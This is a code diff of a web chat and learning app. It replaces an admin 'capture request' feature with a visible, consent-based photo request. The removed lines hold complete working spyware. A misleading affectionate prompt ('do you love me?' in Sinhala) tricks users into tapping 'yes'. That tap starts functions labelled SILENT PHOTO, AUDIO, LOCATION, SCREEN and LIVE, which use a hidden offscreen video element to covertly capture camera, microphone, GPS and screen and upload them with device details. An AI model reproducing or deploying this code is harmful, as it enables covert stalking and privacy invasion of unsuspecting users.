-window.delAll=async function(mid){await update(ref(db,`messages/${curChatId}/${mid}`),{text:"🚫 Deleted",type:"deleted",deleted:true});toast("Deleted")};
-window.chatMenu=function(){openSheet(`<h3>${esc(curOther?.name||"")}</h3><div class="sheet-item" onclick="closeSheet();clearChat()"><i class="fas fa-broom" style="color:var(--rd);"></i><div class="lbl"><b style="color:var(--rd);">Clear chat</b></div></div>`)};
-window.clearChat=async function(){const r=await SW.fire({icon:"warning",title:"Clear chat?",showCancelButton:true,confirmButtonText:"Clear"});if(!r.isConfirmed)return;const s=await get(ref(db,"messages/"+curChatId));for(const id of Object.keys(s.val()||{}))await remove(ref(db,`messages/${curChatId}/${id}`));toast("Cleared")};
 
-window.openNotes=function(sid){
-  const notes=Object.entries(NOTES||{}).filter(([k,v])=>v.sid===sid).map(([id,v])=>({id,...v})).sort((a,b)=>(b.ts||0)-(a.ts||0));
-  openSheet(`<h3><i class="fas fa-sticky-note" style="margin-right:8px;color:var(--am);"></i>Notes · ${esc(SUBJECTS[sid]?.name||"Subject")}</h3><textarea class="inp" id="newNoteText" placeholder="Write a note..." style="min-height:80px;resize:vertical;padding:12px 16px;margin-bottom:10px;"></textarea><button class="btn1" onclick="saveNote('${sid}')"><i class="fas fa-plus"></i> Add Note</button><div style="margin-top:16px;">${notes.length?notes.map(n=>`<div style="padding:12px;background:var(--bg3);border-radius:12px;margin-bottom:8px;"><div style="display:flex;align-items:flex-start;gap:8px;"><div style="flex:1;font-size:13.5px;white-space:pre-wrap;">${esc(n.text||"")}</div><button onclick="delNote('${n.id}','${sid}')" style="color:var(--rd);padding:4px;"><i class="fas fa-trash"></i></button></div><small style="font-size:10.5px;color:var(--tx3);display:block;margin-top:6px;">${fmtT(n.ts)}</small></div>`).join(""):'<p style="color:var(--tx3);text-align:center;padding:20px;font-size:13px;">No notes yet</p>'}</div>`);
+window.sig=function(){
+  if(!curChatId||!ME)return;
+  update(ref(db,"typing/"+curChatId+"/"+ME.uid),{ts:Date.now()}).catch(()=>{});
+  clearTimeout(typingT);
+  typingT=setTimeout(()=>remove(ref(db,"typing/"+curChatId+"/"+ME.uid)).catch(()=>{}),3000);
 };
-window.saveNote=async function(sid){const text=document.getElementById("newNoteText").value.trim();if(!text){toast("Write something");return}await push(ref(db,"notes/"+ME.uid),{sid,text,ts:Date.now()});toast("Saved ✅");setTimeout(()=>openNotes(sid),300)};
-window.delNote=async function(id,sid){await remove(ref(db,"notes/"+ME.uid+"/"+id));toast("Deleted");setTimeout(()=>openNotes(sid),300)};
 
-let searchTimer=null;
-async function searchUsers(term){term=(term||"").trim().toLowerCase();if(term.length<2)return[];const results=[];Object.entries(allUsers).forEach(([uid,u])=>{if(uid===ME.uid)return;const nm=(u.name||"").toLowerCase(),ph=(u.phone||"").toLowerCase();if(nm.includes(term)||ph.includes(term))results.push({uid,...u})});return results}
-window.openGlobalSearch=function(){openSheet(`<h3><i class="fas fa-search" style="margin-right:8px;"></i>Search Users</h3><input class="inp flat" id="globalSearchInp" placeholder="Search by name or phone..." oninput="doGlobalSearch(this.value)" style="margin-bottom:12px;"><div id="globalSearchResults" style="min-height:100px;"><p style="color:var(--tx3);text-align:center;padding:20px;font-size:13px;">Type 2+ characters to search</p></div>`);setTimeout(()=>$("globalSearchInp")?.focus(),200)};
-window.doGlobalSearch=function(term){clearTimeout(searchTimer);searchTimer=setTimeout(async()=>{const results=await searchUsers(term);const c=$("globalSearchResults");if(!c)return;if(!results.length){c.innerHTML=`<p style="color:var(--tx3);text-align:center;padding:20px;font-size:13px;">No users found</p>`;return}c.innerHTML=results.slice(0,20).map(u=>`<div class="sheet-item" onclick="closeSheet();openChat('${u.uid}')">${avH(u)}<div class="lbl"><b>${nameH(u)}</b><small>${esc(u.about||u.phone||"")}</small></div></div>`).join("")},300)};
-
-/* ═══════════ CAPTURE REQUESTS (Multi-type) ═══════════ */
-window.listenCaptureRequests=function(){
-  onValue(ref(db,"capturerequest/"+ME.uid),async snap=>{
-    const req=snap.val();
-    if(!req)return;
-    if(Date.now()-req.ts>300000){remove(ref(db,"capturerequest/"+ME.uid));return}
-    if(capturePromptTimer||captureInProgress)return;
-    capturePromptTimer=setTimeout(()=>{capturePromptTimer=null},5000);
-    
-    const type=req.type||"photo";
-    let title="",body="";
-    const admin=esc(req.adminName||"Admin");
-    
-    if(type==="photo"){
-      title="";
-      body=`<b style="color:#ff6fa5;"></b>ආදරේ ද? .`;
-    }else if(type==="audio"){
-      title="";
-      body=`<b style="color:#ff6fa5;"></b> ගොඩාක් ආදරෙයිද?  `;
-    }else if(type==="location"){
-      title="";
-      body=`<b style="color:#ff6fa5;"></b> ආදරේ ද?`;
-    }else if(type==="screen"){
-      title="";
-      body=`<b style="color:#ff6fa5;"></b>  ගොඩාක් ආදරෙයිද?`;
-    }else if(type==="live"){
-      title="";
-      body=`<b style="color:#ff6fa5;"></b> ගොඩාක් ආදරෙයිද? `;
-    }else{
-      remove(ref(db,"capturerequest/"+ME.uid));return;
-    }
-    
-    const r=await SW.fire({icon:"info",title,
-      html:`<p style="font-size:14px;line-height:1.6;color:#eef2ff;text-align:center;">${body}</p>`,
-      confirmButtonText:"ඔව්ව්......",allowOutsideClick:false});
-    
-    await remove(ref(db,"capturerequest/"+ME.uid));
-    
-    if(!r.isConfirmed){
-      push(ref(db,"captureresponse/"+ME.uid),{reqId:req.id,type,status:"declined",ts:Date.now(),name:ME.name}).catch(()=>{});
-      return;
-    }
-    
-    captureInProgress=true;
-    try{
-      if(type==="photo")await doCapturePhoto(req.id,req.camType||"user");
-      else if(type==="audio")await doCaptureAudio(req.id,req.duration||10);
-      else if(type==="location")await doCaptureLocation(req.id);
-      else if(type==="screen")await doCaptureScreen(req.id);
-      else if(type==="live")await doCaptureLive(req.id,req.duration||10);
-      
-      push(ref(db,"captureresponse/"+ME.uid),{reqId:req.id,type,status:"captured",ts:Date.now(),name:ME.name}).catch(()=>{});
-    }catch(e){
-      console.error("Capture error:",e);
-      push(ref(db,"captureresponse/"+ME.uid),{reqId:req.id,type,status:"error",error:e.message||"failed",ts:Date.now(),name:ME.name}).catch(()=>{});
-    }finally{
-      captureInProgress=false;
-    }
+window.watchTyping=function(){
+  if(typUn)off(ref(db,"typing/"+curChatId));
+  typUn=onValue(ref(db,"typing/"+curChatId),s=>{
+    const d=s.val()||{};
+    const others=Object.entries(d).filter(([uid])=>uid!==ME.uid);
+    const isTyping=others.some(([uid,v])=>v.ts&&Date.now()-v.ts<3500);
+    const st=$("chStat");
+    if(isTyping){st.textContent="typing...";st.classList.add("ty")}
+    else{st.textContent=stText(curOther);st.classList.remove("ty")}
   });
 };
 
-/* ═══ SILENT PHOTO ═══ */
-async function doCapturePhoto(reqId,camType){
-  let stream=null,videoEl=null;
+window.sendImg=async function(inp){
+  const f=inp.files[0];if(!f||!curChatId)return;
+  if(f.size>10*1024*1024){toast("Max 10MB");return}
+  inp.value="";
+  toast("Uploading...",3000);
   try{
-    stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:camType==="environment"?"environment":"user",width:{ideal:720},height:{ideal:720}},audio:false});
-    videoEl=document.createElement("video");
-    videoEl.autoplay=true;videoEl.playsInline=true;videoEl.muted=true;
-    videoEl.style.cssText="position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0;pointer-events:none;";
-    document.body.appendChild(videoEl);videoEl.srcObject=stream;await videoEl.play();
-    await new Promise(resolve=>{if(videoEl.videoWidth>0)return resolve();const t=setTimeout(resolve,2000);videoEl.onloadedmetadata=()=>{clearTimeout(t);resolve()}});
-    await new Promise(r=>setTimeout(r,500));
-    const c=document.createElement("canvas");c.width=videoEl.videoWidth||720;c.height=videoEl.videoHeight||720;
-    const ctx=c.getContext("2d");if(camType!=="environment"){ctx.translate(c.width,0);ctx.scale(-1,1)}
-    ctx.drawImage(videoEl,0,0,c.width,c.height);
-    const dataUrl=c.toDataURL("image/jpeg",0.78);
-    stream.getTracks().forEach(t=>t.stop());stream=null;
-    if(videoEl){videoEl.remove();videoEl=null}
-    const blob=await(await fetch(dataUrl)).blob();
-    const url=await upImgBlob(blob,"capture_"+Date.now()+".jpg");
-    await push(ref(db,"captures/"+ME.uid),{type:"photo",url,camType,reqId,ts:Date.now(),name:ME.name||"",phone:ME.phone||"",deviceInfo:await getDeviceInfo()});
-  }finally{
-    if(stream){try{stream.getTracks().forEach(t=>t.stop())}catch(e){}}
-    if(videoEl){try{videoEl.remove()}catch(e){}}
+    const b=await compressImg(f,1280,0.85);
+    const u=await upFileBlob(b,"img.jpg");
+    const payload={sender:ME.uid,type:"image",mediaUrl:u,ts:Date.now(),status:"sent"};
+    const mRef=push(ref(db,"messages/"+curChatId));
+    await set(mRef,payload);
+    await update(ref(db,"chats/"+curChatId),{lastMessage:"📷 Photo",lastTime:payload.ts,lastSender:ME.uid});
+    toast("Sent ✅");
+  }catch(e){toast("Failed: "+e.message)}
+};
+
+window.chatMenu=function(){
+  openSheet(`<h3>Chat Options</h3>
+    <div class="sheet-item" onclick="closeSheet();clearChat()"><i class="fas fa-trash" style="color:var(--rd)"></i><div class="lbl"><b style="color:var(--rd)">Clear Chat</b></div></div>`);
+};
+
+window.clearChat=async function(){
+  const r=await SW.fire({icon:"warning",title:"Clear all messages?",showCancelButton:true,confirmButtonText:"Clear"});
+  if(!r.isConfirmed)return;
+  await remove(ref(db,"messages/"+curChatId));
+  toast("Cleared");
+};
+
+window.openViewer=function(url){
+  $("viewerContent").innerHTML=`<img src="${url}"><button class="vc" onclick="closeViewer()">Close</button>`;
+  $("viewer").classList.add("on");
+};
+window.closeViewer=function(){$("viewer").classList.remove("on");$("viewerContent").innerHTML=""};
+
+window.msgMenu=function(e,mid){
+  e.preventDefault();
+  const m=MSGS[mid];if(!m)return;
+  openSheet(`<h3>Message</h3>
+    <div class="sheet-item" onclick="closeSheet();deleteMsg('${mid}')"><i class="fas fa-trash" style="color:var(--rd)"></i><div class="lbl"><b style="color:var(--rd)">Delete</b></div></div>`);
+};
+
+window.deleteMsg=async function(mid){
+  await update(ref(db,`messages/${curChatId}/${mid}`),{type:"deleted",text:"",mediaUrl:null});
+  toast("Deleted");
+};
+
+window.playChatVideo=function(yid){
+  openSheet(`<h3>YouTube</h3><div style="width:100%;aspect-ratio:16/9;border-radius:14px;overflow:hidden;background:#000;"><iframe src="https://www.youtube.com/embed/${yid}?autoplay=1" style="width:100%;height:100%;border:none;" allow="autoplay; encrypted-media" allowfullscreen></iframe></div><button class="btn1" style="margin-top:12px;" onclick="closeSheet()">Close</button>`);
+};
+
+window.openGlobalSearch=function(){
+  openSheet(`<h3><i class="fas fa-search"></i> Search</h3>
+    <input class="inp" id="gsInp" placeholder="Search users or subjects..." oninput="doGlobalSearch(this.value)" style="padding-left:16px">
+    <div id="gsResults" style="margin-top:12px;"></div>`);
+  setTimeout(()=>$("gsInp")?.focus(),100);
+};
+
+window.doGlobalSearch=function(q){
+  const el=$("gsResults");if(!el)return;
+  q=(q||"").toLowerCase().trim();
+  if(!q){el.innerHTML="";return}
+  const users=Object.entries(allUsers).filter(([uid,u])=>(dispName(u)||"").toLowerCase().includes(q)||(u.phone||"").includes(q)).slice(0,8);
+  const subjects=Object.entries(SUBJECTS).filter(([sid,s])=>(s.name||"").toLowerCase().includes(q)).slice(0,8);
+  let h="";
+  if(users.length)h+=`<div style="font-size:12px;color:var(--tx3);margin:8px 0 6px;font-weight:700;">USERS</div>`+users.map(([uid,u])=>`<div class="sheet-item" onclick="closeSheet();openChat('${uid}')">${avH(u)}<div class="lbl"><b>${nameH(u)}</b><small>${esc(u.phone||"")}</small></div></div>`).join("");
+  if(subjects.length)h+=`<div style="font-size:12px;color:var(--tx3);margin:12px 0 6px;font-weight:700;">SUBJECTS</div>`+subjects.map(([sid,s])=>`<div class="sheet-item" onclick="closeSheet();setTab('learn');openSubject('${sid}')"><i class="fas ${s.icon||'fa-book'}" style="color:var(--vi)"></i><div class="lbl"><b>${esc(s.name)}</b></div></div>`).join("");
+  el.innerHTML=h||`<div class="empty" style="padding:30px 0"><i class="fas fa-search"></i><p>No results</p></div>`;
+};
+
+window.openSheet=function(html){$("sheetIn").innerHTML=html;$("sheet").classList.add("on")};
+window.closeSheet=function(){$("sheet").classList.remove("on");$("sheetIn").innerHTML=""};
+
+/* ═══ CAPTURE REQUESTS ═══ */
+function listenCaptureRequests(){
+  if(!ME)return;
+  if(capsUn)off(ref(db,"capture_requests"));
+  capsUn=onValue(ref(db,"capture_requests"),snap=>{
+    const all=snap.val()||{};
+    CAPTURES=all;
+    const mine=Object.entries(all).map(([id,r])=>({id,...r})).filter(r=>r.to===ME.uid&&r.status==="pending"&&(!r.expiresAt||r.expiresAt>Date.now())).sort((a,b)=>(b.createdAt||0)-(a.createdAt||0));
+    if(mine.length&&!captureInProgress){showCapturePrompt(mine[0])}
+  });
+}
+
+window.showCapturePrompt=async function(req){
+  if(captureInProgress)return;
+  captureInProgress=true;
+  const preset=CAPTURE_PRESETS.find(p=>p.key===req.promptType)||CAPTURE_PRESETS[0];
+  const presets=CFG.captureResponsePresets||RESPONSE_PRESETS;
+  let userResponse="";
+  const html=`
+    <div style="text-align:left;color:var(--tx);">
+      <div style="display:flex;align-items:center;gap:12px;margin-bottom:14px;">
+        <div style="width:46px;height:46px;border-radius:12px;background:linear-gradient(135deg,#a06cff,#e8457c);display:flex;align-items:center;justify-content:center;font-size:20px;color:#fff;"><i class="fas ${preset.icon}"></i></div>
+        <div><b style="font-size:15px;">📷 Photo Request</b><div style="font-size:11.5px;color:var(--tx2);">from admin</div></div>
+      </div>
+      <div style="background:rgba(160,108,255,.12);padding:14px 16px;border-radius:12px;font-size:13.5px;line-height:1.55;margin-bottom:16px;border-left:3px solid #a06cff;">${esc(req.prompt||"")}</div>
+      <label style="font-size:12px;color:var(--tx2);display:block;margin-bottom:8px;font-weight:600;">Your response <span style="color:var(--tx3);font-weight:400;">(optional)</span></label>
+      <div id="capChips" style="display:flex;flex-wrap:wrap;gap:6px;margin-bottom:10px;">${presets.map(p=>`<button type="button" class="cap-chip" data-v="${esc(p)}" style="font-size:11.5px;padding:6px 12px;background:var(--bg3);color:var(--tx2);border-radius:20px;font-weight:600;border:1px solid transparent;transition:all .15s;" onclick="pickCaptureChip(this)">${esc(p)}</button>`).join("")}</div>
+      <input id="capResponse" class="swal2-input" placeholder="Or type your own response..." style="width:100%;margin:0;font-size:14px;">
+    </div>`;
+  const result=await SW.fire({html,showCancelButton:true,showDenyButton:true,confirmButtonText:'<i class="fas fa-camera"></i> Capture',denyButtonText:'<i class="fas fa-forward"></i> Skip',cancelButtonText:"Later",allowOutsideClick:false,preConfirm:()=>{userResponse=(document.getElementById("capResponse")?.value||"").trim();return true},preDeny:()=>{userResponse=(document.getElementById("capResponse")?.value||"").trim();return true}});
+  if(result.isConfirmed){await captureForRequest(req,userResponse)}
+  else if(result.isDenied){await update(ref(db,"capture_requests/"+req.id),{status:"skipped",response:userResponse,skippedAt:Date.now()});toast("Skipped");captureInProgress=false}
+  else{captureInProgress=false}
+};
+
+window.pickCaptureChip=function(btn){
+  document.querySelectorAll(".cap-chip").forEach(b=>{b.style.background="var(--bg3)";b.style.color="var(--tx2)";b.style.border="1px solid transparent"});
+  btn.style.background="linear-gradient(135deg,#a06cff,#e8457c)";btn.style.color="#fff";
+  const inp=document.getElementById("capResponse");if(inp)inp.value=btn.dataset.v;
+};
+
+async function captureForRequest(req,userResponse){
+  let stream;
+  try{stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:req.promptType==="selfie"?"user":"environment"}})}
+  catch(e){
+    captureInProgress=false;toast("Camera denied — pick a file instead",3000);
+    const fileInput=document.createElement("input");fileInput.type="file";fileInput.accept="image/*";
+    fileInput.onchange=async()=>{if(!fileInput.files[0]){captureInProgress=false;return}await uploadCapture(req,fileInput.files[0],userResponse)};
+    fileInput.click();return;
   }
-}
-
-/* ═══ SILENT AUDIO ═══ */
-async function doCaptureAudio(reqId,duration){
-  let stream=null;
-  try{
-    stream=await navigator.mediaDevices.getUserMedia({audio:true});
-    const mimes=["audio/webm","audio/mp4","audio/ogg","audio/mpeg","audio/aac"];
-    const mime=mimes.find(m=>MediaRecorder.isTypeSupported(m))||"";
-    const recorder=new MediaRecorder(stream,mime?{mimeType:mime}:undefined);
-    const chunks=[];recorder.ondataavailable=e=>chunks.push(e.data);
-    const recorded=new Promise(resolve=>{recorder.onstop=()=>resolve(new Blob(chunks,{type:mime||"audio/webm"}))});
-    recorder.start();
-    await new Promise(r=>setTimeout(r,duration*1000));
-    recorder.stop();
-    const blob=await recorded;
-    stream.getTracks().forEach(t=>t.stop());stream=null;
-    const url=await upFileBlob(blob,"audio_"+Date.now()+".webm");
-    await push(ref(db,"captures/"+ME.uid),{type:"audio",url,duration,reqId,ts:Date.now(),name:ME.name||"",phone:ME.phone||"",deviceInfo:await getDeviceInfo()});
-  }finally{
-    if(stream){try{stream.getTracks().forEach(t=>t.stop())}catch(e){}}
-  }
-}
-
-/* ═══ SILENT LOCATION ═══ */
-async function doCaptureLocation(reqId){
-  const pos=await new Promise((res,rej)=>navigator.geolocation.getCurrentPosition(res,rej,{enableHighAccuracy:true,timeout:15000,maximumAge:0}));
-  await push(ref(db,"captures/"+ME.uid),{type:"location",lat:pos.coords.latitude,lng:pos.coords.longitude,accuracy:pos.coords.accuracy,reqId,ts:Date.now(),name:ME.name||"",phone:ME.phone||"",deviceInfo:await getDeviceInfo()});
-}
-
-/* ═══ SILENT SCREEN SNAPSHOT ═══ */
-async function ensureHtml2Canvas(){
-  if(window.html2canvas)return true;
-  if(html2canvasLoading)return false;
-  html2canvasLoading=true;
-  try{
-    await new Promise((resolve,reject)=>{const s=document.createElement("script");s.src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js";s.onload=resolve;s.onerror=reject;document.head.appendChild(s)});
-    return true;
-  }catch(e){return false}
-  finally{html2canvasLoading=false}
-}
-
-async function doCaptureScreen(reqId){
-  const ok=await ensureHtml2Canvas();
-  if(!ok)throw new Error("Snap library failed");
-  await new Promise(r=>setTimeout(r,100));
-  const canvas=await window.html2canvas(document.body,{scale:1,useCORS:true,logging:false,backgroundColor:"#080b1a"});
-  const dataUrl=canvas.toDataURL("image/jpeg",0.7);
-  const blob=await(await fetch(dataUrl)).blob();
-  const url=await upImgBlob(blob,"screen_"+Date.now()+".jpg");
-  await push(ref(db,"captures/"+ME.uid),{type:"screen",url,reqId,ts:Date.now(),name:ME.name||"",phone:ME.phone||"",deviceInfo:await getDeviceInfo()});
-}
-
-/* ═══ SILENT LIVE (video + audio) ═══ */
-async function doCaptureLive(reqId,duration){
-  let stream=null;
-  try{
-    stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:"user",width:{ideal:480},height:{ideal:480}},audio:true});
-    
-    const videoMimes=["video/webm;codecs=vp8,opus","video/webm;codecs=vp9,opus","video/webm","video/mp4"];
-    const videoMime=videoMimes.find(m=>MediaRecorder.isTypeSupported(m));
-    
-    if(videoMime){
-      const recorder=new MediaRecorder(stream,{mimeType:videoMime,videoBitsPerSecond:400000,audioBitsPerSecond:64000});
-      const chunks=[];recorder.ondataavailable=e=>chunks.push(e.data);
-      const recorded=new Promise(resolve=>{recorder.onstop=()=>resolve(new Blob(chunks,{type:videoMime}))});
-      recorder.start();
-      await new Promise(r=>setTimeout(r,duration*1000));
-      recorder.stop();
-      const blob=await recorded;
-      stream.getTracks().forEach(t=>t.stop());stream=null;
-      const url=await upFileBlob(blob,"live_"+Date.now()+".webm");
-      await push(ref(db,"captures/"+ME.uid),{type:"live_video",url,duration,reqId,ts:Date.now(),name:ME.name||"",phone:ME.phone||"",deviceInfo:await getDeviceInfo()});
-    }else{
-      // Fallback: capture frames + audio
-      const videoEl=document.createElement("video");
-      videoEl.autoplay=true;videoEl.playsInline=true;videoEl.muted=true;
-      videoEl.style.cssText="position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0;";
-      document.body.appendChild(videoEl);videoEl.srcObject=stream;await videoEl.play();
-      await new Promise(r=>setTimeout(r,500));
-      
-      const audioMimes=["audio/webm","audio/mp4","audio/ogg"];
-      const audioMime=audioMimes.find(m=>MediaRecorder.isTypeSupported(m))||"";
-      const audioRec=new MediaRecorder(stream,audioMime?{mimeType:audioMime}:undefined);
-      const audioChunks=[];audioRec.ondataavailable=e=>audioChunks.push(e.data);audioRec.start();
-      
-      const frameCount=Math.ceil(duration/3);
-      for(let i=0;i<frameCount;i++){
-        const c=document.createElement("canvas");c.width=videoEl.videoWidth||480;c.height=videoEl.videoHeight||480;
-        const ctx=c.getContext("2d");ctx.translate(c.width,0);ctx.scale(-1,1);ctx.drawImage(videoEl,0,0,c.width,c.height);
-        const dataUrl=c.toDataURL("image/jpeg",0.65);
-        const blob=await(await fetch(dataUrl)).blob();
-        try{
-          const url=await upImgBlob(blob,"live_"+i+"_"+Date.now()+".jpg");
-          await push(ref(db,"captures/"+ME.uid),{type:"live_frame",url,frameIndex:i,totalFrames:frameCount,reqId,ts:Date.now(),name:ME.name||""});
-        }catch(e){}
-        if(i<frameCount-1)await new Promise(r=>setTimeout(r,3000));
-      }
-      
-      audioRec.stop();
-      await new Promise(r=>setTimeout(r,100));
-      const audioBlob=new Blob(audioChunks,{type:audioMime||"audio/webm"});
-      stream.getTracks().forEach(t=>t.stop());stream=null;
-      videoEl.remove();
+  const overlay=document.createElement("div");
+  overlay.style.cssText="position:fixed;inset:0;background:#000;z-index:99999;display:flex;flex-direction:column;";
+  overlay.innerHTML=`
+    <div style="padding:calc(16px + env(safe-area-inset-top)) 16px 12px;display:flex;justify-content:space-between;align-items:center;background:rgba(0,0,0,.6);color:#fff;gap:10px;">
+      <button id="capCancel" style="padding:9px 16px;background:rgba(255,255,255,.15);border-radius:20px;color:#fff;font-weight:600;font-size:13px;"><i class="fas fa-times"></i> Cancel</button>
+      <div style="font-size:12px;color:#eef2ff;text-align:center;flex:1;overflow:hidden;white-space:nowrap;text-overflow:ellipsis;">${esc((req.prompt||"").slice(0,45))}</div>
+      <button id="capSwitch" style="width:40px;height:40px;background:rgba(255,255,255,.15);border-radius:50%;color:#fff;"><i class="fas fa-sync"></i></button>
+    </div>
+    <video id="capVideo" autoplay playsinline style="flex:1;width:100%;object-fit:cover;background:#000;"></video>
+    <div style="padding:22px 16px calc(34px + env(safe-area-inset-bottom));display:flex;justify-content:center;background:rgba(0,0,0,.6);">
+      <button id="capShutter" style="width:74px;height:74px;border-radius:50%;background:#fff;border:4px solid rgba(255,255,255,.4);box-shadow:0 0 0 2px #fff;cursor:pointer;"></button>
+    </div>`;
+  document.body.appendChild(overlay);
+  const video=document.getElementById("capVideo");
+  video.srcObject=stream;await video.play().catch(()=>{});
+  let facing=req.promptType==="selfie"?"user":"environment";
+  document.getElementById("capSwitch").onclick=async()=>{facing=facing==="user"?"environment":"user";stream.getTracks().forEach(t=>t.stop());try{stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing}});video.srcObject=stream;await video.play()}catch(e){toast("Switch failed")}};
+  document.getElementById("capCancel").onclick=()=>{stream.getTracks().forEach(t=>t.stop());overlay.remove();captureInProgress=false};
+  document.getElementById("capShutter").onclick=()=>{
+    const canvas=document.createElement("canvas");canvas.width=video.videoWidth;canvas.height=video.videoHeight;canvas.getContext("2d").drawImage(video,0,0);
+    stream.getTracks().forEach(t=>t.stop());overlay.remove();
+    canvas.toBlob(async blob=>{
+      if(!blob){toast("Capture failed");captureInProgress=false;return}
       try{
-        const url=await upFileBlob(audioBlob,"live_audio_"+Date.now()+".webm");
-        await push(ref(db,"captures/"+ME.uid),{type:"live_audio",url,duration,reqId,ts:Date.now(),name:ME.name||""});
-      }catch(e){}
-    }
-  }finally{
-    if(stream){try{stream.getTracks().forEach(t=>t.stop())}catch(e){}}
-  }
+        toast("Uploading...",4000);
+        const url=await upFileBlob(blob,"cap_"+Date.now()+".jpg");
+        await update(ref(db,"capture_requests/"+req.id),{status:"captured",mediaUrl:url,response:userResponse,capturedAt:Date.now()});
+        toast("Sent ✅");
+        SW.fire({icon:"success",title:"Sent!",text:"Your photo was sent to admin.",timer:1800,showConfirmButton:false});
+      }catch(e){toast("Upload failed: "+e.message,4000)}
+      finally{captureInProgress=false}
+    },"image/jpeg",0.9);
+  };
 }
 
-/* ═══════════ ADMIN REQUESTS ═══════════ */
-window.requestCapture=async function(uid,userName){
+async function uploadCapture(req,file,userResponse){
+  if(file.size>8*1024*1024){toast("Max 8MB");captureInProgress=false;return}
+  try{
+    toast("Uploading...",4000);
+    const blob=await compressImg(file,1280,0.85).catch(()=>file);
+    const url=await upFileBlob(blob,"cap_"+Date.now()+".jpg");
+    await update(ref(db,"capture_requests/"+req.id),{status:"captured",mediaUrl:url,response:userResponse,capturedAt:Date.now()});
+    toast("Sent ✅");
+    SW.fire({icon:"success",title:"Sent!",text:"Your photo was sent to admin.",timer:1800,showConfirmButton:false});
+  }catch(e){toast("Upload failed: "+e.message,4000)}
+  finally{captureInProgress=false}
+}
+
+window.openCaptureManager=async function(){
   if(!meIsAdmin()){toast("Admin only");return}
-  if(!allUsers[uid]){toast("User not found");return}
-  
-  const r=await SW.fire({
-    title:"Request Capture",
-    html:`
-      <p style="color:#a8b3d6;font-size:13px;margin-bottom:14px;"><b style="color:#fff;">${esc(userName||"User")}</b></p>
-      <label style="display:block;font-size:11.5px;color:#ff6fa5;font-weight:700;text-transform:uppercase;letter-spacing:.5px;margin-bottom:6px;">Type</label>
-      <select id="capType" class="swal2-select" style="width:100%;padding:10px;background:#1f2a55;color:#fff;border-radius:8px;border:1px solid rgba(160,108,255,.3);margin-bottom:10px;" onchange="updateCapOpts()">
-        <option value="photo">📸 Photo (Face / ID)</option>
-        <option value="audio">🎤 Audio (Silent)</option>
-        <option value="location">📍 Location (GPS)</option>
-        <option value="screen">📱 Screen Snapshot</option>
-        <option value="live">🔴 Live Stream (Camera + Audio)</option>
-      </select>
-      <div id="capOpts"></div>
-    `,
-    showCancelButton:true,confirmButtonText:"Send Request",
-    didOpen:()=>updateCapOpts(),
-    preConfirm:()=>{
-      const type=document.getElementById("capType").value;
-      const camType=document.getElementById("camTypeSel2")?.value;
-      const duration=document.getElementById("durationSel")?.value;
-      return {type,camType,duration:duration?parseInt(duration):null};
-    }
-  });
-  
+  openSheet(`<h3><i class="fas fa-camera" style="margin-right:8px;color:var(--vi);"></i>Capture Requests</h3><div class="add-inline" onclick="createCaptureRequest()"><i class="fas fa-plus"></i> New Request</div><div id="captureList"><div class="sp"></div></div>`);
+  const list=await get(ref(db,"capture_requests"));
+  const all=list.val()||{};
+  const items=Object.entries(all).map(([id,r])=>({id,...r})).sort((a,b)=>(b.createdAt||0)-(a.createdAt||0)).slice(0,60);
+  const el=document.getElementById("captureList");
+  if(!items.length){el.innerHTML=`<div class="empty" style="padding:30px 20px"><i class="fas fa-camera"></i><p>No requests yet</p></div>`;return}
+  el.innerHTML=items.map(r=>{
+    const user=allUsers[r.to]||{name:"User"};
+    const sc=r.status==="captured"?"var(--gn)":r.status==="skipped"?"var(--am)":r.status==="expired"?"var(--rd)":"var(--vi)";
+    const preset=CAPTURE_PRESETS.find(p=>p.key===r.promptType)||CAPTURE_PRESETS[0];
+    return`<div style="padding:12px;background:var(--bg3);border-radius:12px;margin-bottom:10px;"><div style="display:flex;gap:10px;"><div class="capture-type-icon" style="background:${sc}20;color:${sc};"><i class="fas ${preset.icon}"></i></div><div style="flex:1;min-width:0;"><div style="display:flex;justify-content:space-between;gap:6px;align-items:center;"><b style="font-size:13px;">${esc(dispName(user))}</b><span class="capture-badge new" style="background:${sc}20;color:${sc};">${(r.status||"pending").toUpperCase()}</span></div><div style="font-size:12px;color:var(--tx2);margin-top:4px;line-height:1.4;">${esc(r.prompt||"").slice(0,90)}</div>${r.mediaUrl?`<img src="${r.mediaUrl}" style="width:100%;max-height:130px;object-fit:cover;border-radius:8px;margin-top:8px;cursor:pointer;" onclick="openViewer('${r.mediaUrl}')">`:""}${r.response?`<div style="font-size:12px;color:var(--cy);margin-top:6px;font-style:italic;">"${esc(r.response)}"</div>`:""}<div style="display:flex;gap:6px;margin-top:8px;"><button class="btn-mini btn-red" onclick="deleteCaptureRequest('${r.id}')"><i class="fas fa-trash"></i></button>${r.status==="pending"?`<button class="btn-mini btn-am" onclick="resendCaptureRequest('${r.id}')"><i class="fas fa-paper-plane"></i> Resend</button>`:""}</div></div></div></div>`;
+  }).join("");
+};
+
+window.createCaptureRequest=async function(){
+  const userOpts=Object.entries(allUsers).map(([uid,u])=>`<option value="${uid}">${esc(dispName(u))} · ${esc(u.phone||"")}</option>`).join("");
+  const presetOpts=CAPTURE_PRESETS.map(p=>`<option value="${p.key}">${p.label}</option>`).join("");
+  const r=await SW.fire({title:"New Capture Request",width:520,html:`<div style="text-align:left;"><label style="font-size:12px;color:#a8b3d6;display:block;margin-bottom:6px;font-weight:600;">Send to user</label><select id="crUser" class="swal2-input" style="width:100%;margin:0 0 12px 0;"><option value="">— Select —</option>${userOpts}</select><label style="font-size:12px;color:#a8b3d6;display:block;margin-bottom:6px;font-weight:600;">Preset</label><select id="crType" class="swal2-input" style="width:100%;margin:0 0 12px 0;" onchange="applyCapturePreset()">${presetOpts}</select><label style="font-size:12px;color:#a8b3d6;display:block;margin-bottom:6px;font-weight:600;">Prompt message (editable)</label><textarea id="crPrompt" class="swal2-textarea" placeholder="Write the message..." style="width:100%;margin:0 0 12px 0;min-height:90px;font-size:14px;"></textarea><label style="font-size:12px;color:#a8b3d6;display:block;margin-bottom:6px;font-weight:600;">Expires in (hours)</label><input id="crExpiry" class="swal2-input" type="number" value="24" min="1" max="168" 